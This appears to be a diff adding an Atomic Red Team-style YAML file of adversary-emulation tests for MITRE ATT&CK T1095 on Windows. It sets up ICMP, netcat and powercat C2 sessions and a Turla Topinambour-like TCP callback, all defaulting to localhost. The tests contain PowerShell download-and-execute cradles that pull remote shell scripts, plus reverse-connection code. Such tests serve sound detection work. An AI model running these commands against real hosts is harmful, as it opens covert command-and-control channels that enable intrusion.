@@ -1,0 +1,92 @@
+technique_id: T1095
+name: Non-Application Layer Protocol
+platform: windows
+tests:
+- name: ICMP C2
+  description: 'This will attempt to  start C2 Session Using ICMP. For information
+    on how to set up the listener
+
+    refer to the following blog: https://www.blackhillsinfosec.com/how-to-c2-over-icmp/'
+  command: 'IEX (New-Object System.Net.WebClient).Downloadstring(''https://raw.githubusercontent.com/samratashok/nishang/c75da7f91fcc356f846e09eab0cfd7f296ebf746/Shells/Invoke-PowerShellIcmp.ps1'')
+
+    Invoke-PowerShellIcmp -IPAddress #{server_ip}
+
+    '
+  cleanup: ''
+  input_arguments:
+    server_ip:
+      description: The IP address of the listening server
+      type: string
+      default: 127.0.0.1
+- name: Netcat C2
+  description: "Start C2 Session Using Ncat\nTo start the listener on a Linux device,\
+    \ type the following: \nnc -l -p <port>"
+  command: 'cmd /c "#{ncat_exe}" #{server_ip} #{server_port}
+
+    '
+  cleanup: ''
+  input_arguments:
+    server_port:
+      description: The port for the C2 connection
+      type: integer
+      default: '80'
+    ncat_exe:
+      description: The location of ncat.exe
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\T1095\nmap-7.80\ncat.exe
+    ncat_path:
+      description: The folder path of ncat.exe
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\T1095
+    server_ip:
+      description: The IP address or domain name of the listening server
+      type: string
+      default: 127.0.0.1
+- name: Powercat C2
+  description: "Start C2 Session Using Powercat\nTo start the listener on a Linux\
+    \ device, type the following: \nnc -l -p <port>"
+  command: 'IEX (New-Object System.Net.Webclient).Downloadstring(''https://raw.githubusercontent.com/besimorhino/powercat/ff755efeb2abc3f02fa0640cd01b87c4a59d6bb5/powercat.ps1'')
+
+    powercat -c #{server_ip} -p #{server_port}
+
+    '
+  cleanup: ''
+  input_arguments:
+    server_ip:
+      description: The IP address or domain name of the listening server
+      type: string
+      default: 127.0.0.1
+    server_port:
+      description: The port for the C2 connection
+      type: integer
+      default: '80'
+- name: Turla Topinambour TCP Callback via Inline .NET
+  description: 'Attempts a TCP socket connection to a specified IP on port 13277 with
+    a .NET payload, mirroring how Topinambour connects to hardcoded C2 addresses to
+    establish a remote shell.
+
+    Defaults to 127.0.0.1 so the attempt fails safely without a listener. The socket
+    has a 5 second connection
+
+    timeout via Poll, and a 20 second receive timeout.
+
+
+    Reference: https://securelist.com/turla-renews-its-arsenal-with-topinambour/91687/'
+  command: "$callbackIP = \"#{callback_ip}\"\nAdd-Type @\"\nusing System;\nusing System.Net;\n\
+    using System.Net.Sockets;\n\npublic class TopinambourCallback {\n    public static\
+    \ void Connect(string ip) {\n        IPAddress addr = IPAddress.Parse(ip);\n \
+    \       IPEndPoint remoteEP = new IPEndPoint(addr, 13277);\n        Socket socket\
+    \ = new Socket(addr.AddressFamily, SocketType.Stream, ProtocolType.Tcp);\n   \
+    \     socket.ReceiveTimeout = 20000;\n        socket.SendTimeout = 60000;\n  \
+    \      socket.Blocking = false;\n        try { socket.Connect(remoteEP); } catch\
+    \ (SocketException) { }\n        if (!socket.Poll(5000000, SelectMode.SelectWrite))\
+    \ {\n            socket.Close();\n            return;\n        }\n        socket.Blocking\
+    \ = true;\n        byte[] array = new byte[4];\n        socket.Receive(array,\
+    \ 4, SocketFlags.None);\n        socket.Close();\n    }\n}\n\"@\ntry { [TopinambourCallback]::Connect($callbackIP)\
+    \ } catch { }\n"
+  cleanup: ''
+  input_arguments:
+    callback_ip:
+      description: IP address to connect back to (simulates C2 server)
+      type: string
+      default: 127.0.0.1
